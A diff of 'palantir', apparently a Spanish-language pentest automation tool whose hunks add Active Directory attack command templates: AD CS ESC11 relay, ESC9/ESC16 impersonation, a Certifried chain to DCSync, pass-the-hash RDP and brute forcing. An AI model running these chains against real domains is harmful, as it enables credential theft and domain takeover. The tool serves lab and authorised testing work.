+                _attach_cmd(res, _adcs_crit, [_req_cmd, _auth_cmd])
+                # N8: el UnPAC de 'certipy auth' a veces falla (reloj/KDC parcheado) → damos la
+                # cadena MANUAL de PKINITtools (gettgtpkinit→getnthash) como fallback en los pasos
+                # (no en quick_wins: el camino primario sigue siendo el par req/auth de arriba).
+                res["next"].append(_pkinit_fb)
+            else:
+                # Solo hay ESC de nivel-CA/multi-paso: titular honesto (no promete un req plano) y
+                # los comandos concretos los dan las ramas dedicadas (ESC7/ESC9/ESC11/ESC16…).
+                _adcs_crit = (
+                    f"AD CS: configuración de CA/plantilla vulnerable {', '.join(_tmpl_escs)} — un 'certipy req' "
+                    "plano NO escala aquí; sigue los pasos concretos de abajo (relay a la CA, UPN-swap, agente de "
+                    "inscripción…) y la salida cruda de 'certipy find' (paso MANUAL)")
+                res["findings"].append(("critica", _adcs_crit))
             # Fluffy (en vivo): 'certipy req' reventó con 'Failed to get DCE RPC connection' /
             # 'No route to host' (errno 113) / 'NETBIOS ... timed out'. Es un fallo de RED del
             # túnel, NO de certipy ni de la cadena: 'req' usa RPC (named pipe 445 → fallback al
@@ -18473,9 +18945,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # cert de la víctima. Paso activo (coerción) → solo sugerencia.
             if "ESC11" in escs:
                 res["next"].append(
-                    f"certipy relay -target 'rpc://{ip}' -ca {_ca0}   # ESC11: relay NTLM al RPC/ICPR de la "
-                    "CA — coacciona a una cuenta de equipo/DC (PetitPotam/Coercer) hacia tu host para que su "
-                    "autenticación emita un cert; luego 'certipy auth -pfx <victima>.pfx' (paso MANUAL/activo)")
+                    f"certipy relay -target 'rpc://{_pcf['ca_dns'][0] if _pcf['ca_dns'] else ip}' -ca {_ca0}   # ESC11: "
+                    "relay NTLM al RPC/ICPR de la CA — el endpoint ICPR vive en el HOST DE LA CA, no siempre en el "
+                    "DC (si difiere, pon ahí el host de la CA). Coacciona a una cuenta de equipo/DC (PetitPotam/"
+                    "Coercer) hacia tu host para que su autenticación emita un cert; luego 'certipy auth -pfx "
+                    "<victima>.pfx' (paso MANUAL/activo)")
             # G7: ESC13 — la plantilla tiene una Issuance Policy ligada a un grupo AD
             # (msDS-OIDToGroupLink): el cert emitido CONCEDE la pertenencia a ese grupo al
             # autenticar. No hay flag especial — se pide normal y el OID/grupo se ve en la
@@ -18549,7 +19023,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                     "(GenericWrite/shadow). Antes 'certipy account ... -user VICTIMA read' APUNTA su UPN real; "
                     "aquí pones su UPN = sAMAccountName del objetivo ('administrator', SIN @dominio)")
                 res["next"].append(
-                    f"KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} -template {_tplq('ESC9')}   # ESC9 "
+                    f"KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} -target {_ca_tgt_q} -template {_tplq('ESC9')}   # ESC9 "
                     "paso 2/3: pide el cert COMO la víctima (UPN=administrator; el cert sale SIN SID) → "
                     "administrator.pfx. Si no tienes su pass, antes 'certipy shadow ... -account VICTIMA auto' "
                     "saca su TGT (VICTIMA.ccache)")
@@ -18583,7 +19057,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                     "-user VICTIMA update   # ESC16: la CA omite el SID en TODOS los certs → como ESC9 a nivel CA "
                     "(cualquier plantilla de auth cliente, p.ej. 'User', sirve). Cadena: 'account ... -user VICTIMA read' "
                     f"(apunta UPN) → este update → 'KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} "
-                    f"-template {_tpl0}' → 'account ... -upn VICTIMA@{domain} ... update' RESTAURA → 'certipy auth "
+                    f"-target {_ca_tgt_q} -template {_tpl0}' → 'account ... -upn VICTIMA@{domain} ... update' RESTAURA → 'certipy auth "
                     f"-dc-ip {ip} -pfx administrator.pfx -username administrator -domain {domain}'. UPN COMPLETO "
                     "('administrator@dominio', no pelado): el pelado dio constraint-violation en vivo (fluffy). "
                     "Necesita control de una víctima inscribible (cadena MANUAL)")
@@ -18619,6 +19093,22 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 f"control de la PKI; míralo con BloodHound/dacledit). ESC14 (escritura en altSecurityIdentities "
                 f"de una víctima → mapeo explícito; mira ese atributo por LDAP/BloodHound, certipy no lo explota). "
                 f"ESC12 (shell en el host de la CA: clave en YubiHSM + PIN en registro) (paso MANUAL)")
+        # Certifried (CVE-2022-26923): camino a DA por AD CS que NO necesita plantilla vulnerable —
+        # basta MAQ>0 + una CA. Un usuario normal crea un equipo, le pone el dNSHostName del DC y pide
+        # un cert de la plantilla POR DEFECTO 'Machine' (el SAN lleva ese dNSHostName); en un DC SIN el
+        # parche de may-2022 el cert autentica COMO el DC → DCSync. Solo si MAQ>0 (alta) y hay CA; es
+        # condicional (DC sin parche) → se etiqueta como OPCIONAL para no meter ruido. Cadena MANUAL.
+        if _certipy_has_ca(out) and maq_f and maq_f[0] == "alta":
+            _certf_dc = dc_host or f"dc01.{domain}"
+            _certf_pfx = _certf_dc.split(".")[0]
+            res["next"].append(
+                f"certipy account create -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} "
+                f"-user evilpc -dns {_certf_dc} -pass 'Passw0rd123!'   "
+                f"# (OPCIONAL/condicional) Certifried CVE-2022-26923 — SOLO en un DC SIN el parche de may-2022. "
+                f"MAQ>0 + AD CS presente → crea un equipo con dNSHostName = el del DC. Luego: "
+                f"certipy req -u 'evilpc$'@{domain} -p 'Passw0rd123!' -ca CA_NAME -template Machine -target {_certf_dc} -dc-ip {ip} "
+                f"(sale {_certf_pfx}.pfx por el SAN) y certipy auth -pfx {_certf_pfx}.pfx -dc-ip {ip} → autentica COMO el DC → DCSync. "
+                f"Ajusta {_certf_dc}/CA_NAME; si da constraint-violation, limpia el servicePrincipalName del equipo creado. palantir no ejecuta nada.")
     elif certipy and not domain:
         res["next"].append(
             f"certipy find -u {shlex.quote(u)}@DOMINIO {certipy_shown_sec} -dc-ip {ip} -vulnerable -stdout   # "
@@ -18682,7 +19172,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # use_krb (NTLM restringido en el DC): mismo arreglo que GetUserSPNs/GetNPUsers arriba —
         # sin '-k' aquí secretsdump negocia NTLM y falla, y el DCSync-check se reportaba en
         # silencio como "sin derechos" (falso negativo) en vez de "no se pudo comprobar".
-        auth_s = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
+        auth_s = (["-hashes", _impacket_hashes(secret)] if is_hash else []) + (["-k"] if use_krb else [])
         real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{ip}"
         shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
         shown_hs = "-hashes *** " if is_hash else ""   # misma convención que GetUserSPNs/GetNPUsers
@@ -18773,7 +19263,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     if adidnsdump and domain:
         dns_outfile = str(base / "adidnsdump_records.csv") if base else "adidnsdump_records.csv"
         adns_user = f"{domain}\\{u}"
-        adns_pw = f"{_LM_HASH_EMPTY}:{secret}" if is_hash else (secret or "")
+        adns_pw = _impacket_hashes(secret) if is_hash else (secret or "")
         # Borra un CSV de una ejecución/--resume anterior: si adidnsdump falla ahora, no se deben
         # informar como actuales registros viejos (auditoría E4).
         try:
@@ -19554,6 +20044,7 @@ def _pool_add(pool, user, secret, is_hash):
         warn(f"credencial descartada del pool de reutilización (byte NUL — artefacto binario del "
              f"volcado, no una credencial real): «{user!r}»")
         return
+    _register_secret(secret)   # enmascárala en commands.log/--verbose si --hide-secrets (nxc hace eco)
     if any(c["user"] == user and c["secret"] == secret and c["is_hash"] == bool(is_hash) for c in pool):
         return
     pool.append({"user": user, "secret": secret, "is_hash": bool(is_hash)})
@@ -19688,7 +20179,7 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                         "Windows Server 2016/2012, NLA desactivada o seguridad RDP clásica sin TLS/CredSSP) — "
                         "NO la des por inválida sin comprobarlo a mano."))
                     res["next"].append(
-                        f"xfreerdp /v:{ip} /u:{u} {'/pth:' + _sec_disp(secret, True) if ch else '/p:' + _sec_disp(secret)} "
+                        f"{_rdp_bin()} /v:{ip} /u:{u} {'/pth:' + _sec_disp(secret, True) if ch else '/p:' + _sec_disp(secret)} "
                         "/sec:rdp /cert:ignore   # verifica a mano: nxc (aardwolf) puede dar un falso negativo "
                         "CredSSP/TLS contra RDP legacy (/sec:rdp fuerza seguridad RDP clásica, sin NLA/CredSSP)")
                 use_krb = False
@@ -20105,7 +20596,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     "2016/2012, NLA desactivada o seguridad RDP clásica sin TLS/CredSSP) — NO la des por "
                     "inválida sin comprobarlo a mano."))
                 res["next"].append(
-                    f"xfreerdp /v:{ip} /u:{u} {xf_auth} /sec:rdp /cert:ignore   # verifica a mano: nxc "
+                    f"{_rdp_bin()} /v:{ip} /u:{u} {xf_auth} /sec:rdp /cert:ignore   # verifica a mano: nxc "
                     "(aardwolf) puede dar un falso negativo CredSSP/TLS contra RDP legacy (/sec:rdp fuerza "
                     "seguridad RDP clásica, sin NLA/CredSSP; FreeRDP sí lo maneja bien)")
             use_krb = False
@@ -21666,8 +22157,11 @@ if(bc)bc.onclick=()=>document.querySelectorAll('details').forEach(d=>d.open=fals
 // Copiar TODOS los comandos sugeridos (en orden de aparición, sin repetir) — para pegar el plan
 // de ataque entero en la terminal de un tirón.
 const ca=document.getElementById('copyall');
+// Se excluyen los botones data-ref (plantillas de REFERENCIA del apéndice ACL/DACL, llenas de
+// placeholders <DC>/<DOM>/ME/VICTIMA) — su copia individual sigue funcionando, pero NO se mezclan
+// en el «pega el plan entero»: ahí solo deben ir next-steps/quick-wins/recon ejecutables de verdad.
 if(ca)ca.onclick=()=>{const seen=new Set(),cmds=[];
-document.querySelectorAll('button.copy').forEach(b=>{const c=(b.dataset.cmd||'').trim();
+document.querySelectorAll('button.copy:not([data-ref])').forEach(b=>{const c=(b.dataset.cmd||'').trim();
 if(c&&!seen.has(c)){seen.add(c);cmds.push(c);}});
 palCopy(cmds.join('\\n'),()=>{const o=ca.textContent;ca.textContent='✓ '+cmds.length+' copiados';
 ca.classList.add('ok');setTimeout(()=>{ca.textContent=o;ca.classList.remove('ok');},1400);});};
@@ -21715,11 +22209,15 @@ def _fmt_size(length):
         return _h(str(length))
 
 
-def _copy_btn(cmd):
+def _copy_btn(cmd, ref=False):
     """Botón ⧉ que copia `cmd` al portapapeles (el texto va en data-cmd, escapado para
     el atributo; el JS del informe lo lee). Así no hay que seleccionar a mano comandos
-    largos (enum4linux, nxc con credenciales…) para pegarlos en la terminal."""
-    return f'<button class="copy" type="button" data-cmd="{_h(cmd)}" title="copiar comando">⧉</button>'
+    largos (enum4linux, nxc con credenciales…) para pegarlos en la terminal.
+    ref=True marca el botón como plantilla de REFERENCIA (apéndice ACL/DACL, con placeholders
+    <DC>/<DOM>/ME/VICTIMA): su copia individual sigue, pero «Copiar comandos» (copyall) lo SALTA
+    para no meter plantillas no ejecutables en medio del plan de ataque."""
+    _ref = ' data-ref="1"' if ref else ''
+    return f'<button class="copy"{_ref} type="button" data-cmd="{_h(cmd)}" title="copiar comando">⧉</button>'
 
 
 def _html_findings_block(findings, group=False):
@@ -21930,17 +22428,23 @@ def _html_cards(services, footprints, all_findings):
                 else "var(--high)" if "alta" in _band
                 else "var(--med)" if "media" in _band else "var(--green)")
     _meter = f'<div class="meter"><i style="width:{_pt["score"]}%;background:{_bandcol}"></i></div>'
+    # Desglose auditable como tooltip de la tarjeta de Exposición: el lector ve POR QUÉ el score es
+    # el que es (conteos por severidad + presión) sin abrir findings.json. 5º campo = atributo title
+    # YA construido (o ""), para no meter comillas escapadas dentro de una f-string (prohibido en 3.10).
+    _expo_bd = _posture_breakdown(_pt)
+    _expo_attr = (' title="' + _h(_expo_bd) + '"') if _expo_bd else ""
     cards = [
-        ("Puertos abiertos", len(services), "", ""),
-        ("Protocolos", n_protos, "", ""),
-        ("Críticas", n_crit, "sev-critica" if n_crit else "", ""),
-        ("Altas", n_alta, "sev-alta" if n_alta else "", ""),
-        ("Hallazgos", len(all_findings), "", ""),
-        (f"Exposición · {_pt['band']}", f"{_pt['score']}/100", "accent", _meter),
+        ("Puertos abiertos", len(services), "", "", ""),
+        ("Protocolos", n_protos, "", "", ""),
+        ("Críticas", n_crit, "sev-critica" if n_crit else "", "", ""),
+        ("Altas", n_alta, "sev-alta" if n_alta else "", "", ""),
+        ("Hallazgos", len(all_findings), "", "", ""),
+        (f"Exposición · {_pt['band']}", f"{_pt['score']}/100", "accent", _meter, _expo_attr),
     ]
     cards_html = "".join(
-        f'<div class="card {cls}"><div class="n">{n}</div><div class="l">{_h(l)}</div>{meter}</div>'
-        for l, n, cls, meter in cards)
+        f'<div class="card {cls}"{title_attr}>'
+        f'<div class="n">{n}</div><div class="l">{_h(l)}</div>{meter}</div>'
+        for l, n, cls, meter, title_attr in cards)
     return cards_html, _bandcol, _pt
 
 
@@ -22263,7 +22767,8 @@ def _html_appendices(all_findings):
             _steps_html = []
             for _st in _ab["steps"]:
                 _cmd_part = _st.split("   #", 1)[0].rstrip()   # el comando real (sin el comentario inline)
-                _btn = _copy_btn(_cmd_part) if (_cmd_part and not _cmd_part.startswith("#")) else ""
+                # ref=True: son plantillas con placeholders (<DC>/<DOM>/ME/VICTIMA) → copyall las salta
+                _btn = _copy_btn(_cmd_part, ref=True) if (_cmd_part and not _cmd_part.startswith("#")) else ""
                 _steps_html.append(f'<li><code>{_h(_st)}</code>{_btn}</li>')
             _acl_blocks.append(
                 f'<h4 class="subhead">{_h(_ab["edge"])}</h4>'
@@ -22306,7 +22811,7 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
 <header>
   <div class="brand"><span class="dot"></span>palantir</div>
   <div class="hmeta">recon de <b>{_h(ip)}{title_extra}</b>{sub_domain}<br>generado {_h(when)}{_prelim_txt}</div>
-  <div class="hexpo"><span class="expo-chip"><span class="dotc" style="background:{_bandcol}"></span>Exposición {_pt['score']}/100 · {_h(_pt['band'])}</span></div>
+  <div class="hexpo"><span class="expo-chip"{f' title="{_h(_posture_breakdown(_pt))}"' if _posture_breakdown(_pt) else ''}><span class="dotc" style="background:{_bandcol}"></span>Exposición {_pt['score']}/100 · {_h(_pt['band'])}</span></div>
 </header>
 <div class="wrap">
   <div class="cards">{cards_html}</div>
@@ -22400,8 +22905,10 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
                                ("info", "info"), ("baja", "bajas")) if _sc.get(k))
         _pt = _posture_score(all_findings)
         L += [f"## Hallazgos ({len(all_findings)})", ""]
+        _expo_bd = _posture_breakdown(_pt)
         L += [f"**Exposición:** {_pt['score']}/100 ({_pt['band']}) "
-              "_— heurística de triage sobre señales detectadas, no es compromiso confirmado_", ""]
+              "_— heurística de triage sobre señales detectadas, no es compromiso confirmado_"
+              + (f" · desglose: {_expo_bd}" if _expo_bd else ""), ""]
         if _summary:
             L += [f"_{_summary}_", ""]
         L += ["_Confianza (ortogonal a la severidad): **confirmado** = observado de primera mano · "
@@ -22647,6 +23154,35 @@ def write_reports(base, ip, services, host, footprints, vulns, domains, web_hits
                                             encoding="utf-8")
         if not quiet:
             good(f"JSON: {base / 'findings.json'}")
+        # ATT&CK Navigator layer (v4.5): la etiqueta MITRE se construyó justo para "permitir una
+        # matriz Navigator", pero el 'mitre' de findings.json va en la forma PROPIA de palantir
+        # ({id,name,n,sample}), no en el esquema de capa de Navigator (techniqueID/score/enabled).
+        # Se emite un attack_navigator.json cargable directamente en https://mitre-attack.github.io/
+        # attack-navigator/ — heatmap por nº de hallazgos que tocan cada técnica. Solo si hay técnicas
+        # (una capa con techniques=[] no aporta nada). Su propio try/except: un fallo aquí no debe
+        # tirar el findings.json ya escrito. maxValue se saca del dato (si fuese 0==min, Navigator
+        # divide (score-min)/(max-min) → NaN y el heatmap no colorea).
+        try:
+            _mt = _mitre_tags(_fin_json)
+            if _mt:
+                _nav_max = max((t["n"] for t in _mt), default=1)
+                _nav_layer = {
+                    "name": f"palantir {ip}",
+                    "versions": {"attack": "16", "navigator": "5.1.0", "layer": "4.5"},
+                    "domain": "enterprise-attack",
+                    "description": "palantir recon → ATT&CK (mapeo heurístico por hallazgo, NO compromiso confirmado)",
+                    "techniques": [{"techniqueID": t["id"], "score": t["n"],
+                                    "comment": (t["sample"] or "")[:200], "enabled": True, "color": ""}
+                                   for t in _mt],
+                    "gradient": {"colors": ["#ffe766", "#ff6666"], "minValue": 0, "maxValue": _nav_max},
+                    "sorting": 0, "legendItems": [],
+                }
+                (base / "attack_navigator.json").write_text(
+                    json.dumps(_nav_layer, indent=2, ensure_ascii=False), encoding="utf-8")
+                if not quiet:
+                    good(f"JSON: {base / 'attack_navigator.json'} (capa ATT&CK Navigator, {len(_mt)} técnicas)")
+        except Exception as _nav_e:
+            warn(f"no pude generar la capa ATT&CK Navigator: {_nav_e}")
     except Exception as e:
         err(f"no pude generar el JSON: {e}")
         traceback.print_exc()
@@ -23442,13 +23978,14 @@ TOOL_PKGS = {
     "nikto":            ("nikto", "web: escaneo de vulnerabilidades/config conocidas (--nikto, opt-in — lento)", ("nikto",)),
     "wpscan":           ("wpscan", "CMS: WPScan contra WordPress — plugins/temas/usuarios/vulns (--cms-scan, opt-in)", ("cms",)),
     "joomscan":         ("joomscan", "CMS: JoomScan contra Joomla (--cms-scan, opt-in)", ("cms",)),
+    "droopescan":       (None, "CMS: droopescan contra Drupal — versión/módulos/temas/rutas (--cms-scan, opt-in; NO está en apt → pip/pipx install droopescan)", ("cms",)),
     "katana":           ("katana", "web: crawling real con katana — sigue enlaces/JS/formularios de verdad (--crawl, opt-in)", ("crawl",)),
     "dalfox":           ("dalfox", "web: XSS — minería de parámetros reflejados + detección de contexto sobre las URLs crawleadas (SUGERIDO en los pasos tras --crawl; palantir no lo ejecuta)", ("crawl",)),
     "nuclei":           ("nuclei", "web: nuclei — plantillas de CVEs/exposiciones/misconfig (--nuclei, opt-in — lento/ruidoso)", ("nuclei",)),
     "searchsploit":     ("exploitdb", "exploits conocidos (consulta offline)", ("sploit",)),
     "certipy":          (None, "AD CS: enumera plantillas de certificados vulnerables (ESC1-8) con una credencial de dominio ya validada — Fase 5d (no está en apt → pip/pipx install certipy-ad)", ("creds",)),
     "creds":            (None, "Web: credenciales por defecto de productos fingerprintados por whatweb (Jenkins/Grafana/Tomcat…) — consulta local (no está en apt → pipx install defaultcreds-cheat-sheet)", ("foot",)),
-    "hydra":            ("hydra", "Fuerza bruta de LISTAS (-U/-P) en SSH/FTP/SMB — Fase 5d (más rápido que nxc y sin su bug de paramiko por SSH)", ("foot",)),
+    "hydra":            ("hydra", "Fuerza bruta de LISTAS (-U/-P) en SSH/FTP/SMB — Fase 5d (más rápido que nxc y sin su bug de paramiko por SSH)", ("creds",)),
     "sshpass":          ("sshpass", "SSH: con una credencial ya validada, enumera sudo -l/SUID/SGID/capabilities/cron de solo lectura (equivalente al primer barrido de linPEAS) — Fase 5c/5d, nunca el módulo ssh de nxc (bug de paramiko)", ("creds",)),
     "linux-exploit-suggester": (None, "SSH: cruza el kernel real (uname -r, Fase 5c/5d) con una base curada de CVEs de privesc EN LOCAL, nunca contra el objetivo (no está en apt → github.com/mzet-/linux-exploit-suggester)", ("creds",)),
     "brutespray":       (None, "Fuerza bruta de LISTAS (-U/-P) en telnet/pop3/imap/redis/snmp/smtp — Fase 5d (únicos protocolos sin módulo nxc/hydra propio; no está en apt → github.com/x90skysn3k/brutespray)", ("creds",)),
@@ -23591,6 +24128,7 @@ def preflight(args, check_all=False, check_only=False):
             apt = (["sudo"] if not is_root() else []) + ["apt-get", "install", "-y"] + installable
             info("Instalando con apt: " + " ".join(installable))
             run(apt, timeout=900)
+            _invalidate_tool_caches()   # lo recién instalado debe verse ya en la recomprobación de abajo
             still = [t for t, p, _ in missing if p and not _tool_present(t)]
             if still:
                 warn("Siguen sin detectarse tras apt (revisa la salida): " + ", ".join(still))
@@ -23603,6 +24141,7 @@ def preflight(args, check_all=False, check_only=False):
                 ok, detail = _FETCHABLE_RESOURCES[tool]["fetch"]()
             except Exception as e:     # un fetcher nunca debe tumbar el resto de preflight
                 ok, detail = False, str(e)
+            _invalidate_tool_caches()   # el fetcher pudo dejar el binario en PATH/.local/bin
             if ok and _tool_present(tool):
                 good(f"{tool} instalado correctamente.")
             else:
@@ -24850,7 +25389,8 @@ def run_one(ip, name, args, folder=None):
                     if wfpr is not None:
                         _ffp = f"ffuf {p['port']}:"
                         wfpr["findings"] = [fnd for fnd in wfpr["findings"] if not str(fnd[1]).startswith(_ffp)]
-                        wfpr["findings"].extend(_ffuf_hit_findings(p["port"], hits_now, partial=live.partial))
+                        _wbase = f"{web_scheme(p)}://{ip}:{p['port']}/"
+                        wfpr["findings"].extend(_ffuf_hit_findings(p["port"], hits_now, partial=live.partial, base_url=_wbase))
                     _write_report(preliminary=True, quiet=True)   # informe en vivo: crece mientras ffuf corre
                     return hits_now
 
@@ -25156,7 +25696,16 @@ def _build_argparser():
     main() en v2.32.0 (main() tenía 563 líneas; esto solo era más de la mitad, puro código
     declarativo add_argument(...) sin ninguna rama/decisión). main() solo le añade rc_args +
     sys.argv y llama a parse_args()."""
-    ap = argparse.ArgumentParser(description="palantir — recon guiado por Nmap (Kali).")
+    _EJEMPLOS = (
+        "ejemplos:\n"
+        "  sudo palantir 10.10.10.5                         # recon básico de una máquina\n"
+        "  sudo palantir 10.10.10.5 -D dominio.htb          # AD / Domain Controller (añade -u user -p 'Pass1' si tienes credencial)\n"
+        "  proxychains palantir 10.10.10.5 --tunnel         # a través de un pivot/SOCKS (ligolo-ng, chisel…)\n"
+        "  palantir 10.10.10.5 --resume -u user -p 'Pass1'  # reanuda el escaneo y mete una credencial válida\n"
+        "  palantir 10.10.10.5 --port 80,443,8000-8100      # acota el alcance (coma y rangos estilo nmap)\n"
+        "  palantir --install-missing                       # instala las herramientas que falten y sale\n")
+    ap = argparse.ArgumentParser(description="palantir — recon guiado por Nmap (Kali).",
+                                 epilog=_EJEMPLOS, formatter_class=argparse.RawDescriptionHelpFormatter)
     ap.add_argument("-V", "--version", action="version",
                     version=f"palantir {__version__}",
                     help="Muestra la versión y sale.")
@@ -25236,9 +25785,10 @@ def _build_argparser():
                          "aun así es un paso ACTIVO (solo contra un DC con dominio resuelto).")
     g_escaneo.add_argument("--top", action="store_true", help="Solo top-1000 puertos (más rápido).")
     g_escaneo.add_argument("--port", metavar="PUERTOS",
-                    help="Restringe TODO el escaneo a estos puertos (coma: 80,443,38490) en vez de "
-                         "barrer -p-/--top-ports — útil cuando ya sabes el puerto (p. ej. labs de HTB "
-                         "Academy con un puerto aleatorio dado para Virtual Hosts). Ignora --top. "
+                    help="Restringe TODO el escaneo a estos puertos (coma y rangos estilo nmap: "
+                         "80,443,8000-8100) en vez de barrer -p-/--top-ports — útil cuando ya sabes el "
+                         "puerto (p. ej. labs de HTB Academy con un puerto aleatorio dado para Virtual "
+                         "Hosts). Ignora --top. "
                          "Sin alias corto a propósito: -p ya es de --pass, confundirlos bajo presión "
                          "de examen cambia 'qué puertos escaneo' por 'con qué contraseña pruebo'.")
     g_escaneo.add_argument("--min-rate", type=int, default=5000,
@@ -25528,6 +26078,11 @@ def main():
     global USERENUM_WORDLIST, NO_USERENUM, SPRAY_PASSWORDS, SHOW_SECRETS, VERBOSE, LOOT, LOOT_MAX_MB
     global FUZZ_BUDGET_S
     SHOW_SECRETS = not args.hide_secrets
+    # Registra la credencial aportada (una sola --pass/--hash) para enmascararla en commands.log y el
+    # eco de --verbose si --hide-secrets. Las wordlists -U/-P NO se registran (serían miles de
+    # entradas y volverían lento cada run_capture); los aciertos de spray entran por el pool (_pool_add).
+    _register_secret(_unquote_cred(args.password) if args.password else None)
+    _register_secret(_unquote_cred(getattr(args, "hash", None)) if getattr(args, "hash", None) else None)
     VERBOSE = args.verbose
     RESUME = args.resume
     if args.fuzz_budget is not None:
@@ -25558,6 +26113,17 @@ def main():
     SPRAY_PASSWORDS = [p for p in (args.spray.split(",") if args.spray else []) if p] or None
     if args.snmp_wordlist:
         SNMP_WORDLIST = args.snmp_wordlist
+
+    # Un -U/-P/--creds-file con la RUTA mal escrita antes se tragaba en silencio: _read_cred_list /
+    # parse_provided_creds solo hacían warn() y devolvían [] → cero combinaciones → la Fase 5d (creds)
+    # no hacía NADA, con el único aviso enterrado en medio del escaneo. Se comprueba por adelantado y
+    # se aborta en claro: estos ficheros son la ENTRADA de toda la fase, un fallo silencioso ahí es
+    # peor que no pasarlos (el operador cree que probó credenciales y no probó ninguna).
+    for _ca, _cf in (("-U/--user-list", args.user_list), ("-P/--pass-list", args.pass_list),
+                     ("--creds-file", args.creds_file)):
+        if _cf and not Path(_cf).is_file():
+            err(f"{_ca} {_cf}: la ruta no existe o no es un fichero — abortando (sin esto la fase de "
+                "credenciales no probaría nada). Corrige la ruta o quita el flag."); return 1
 
     specs = []
     if args.targets:
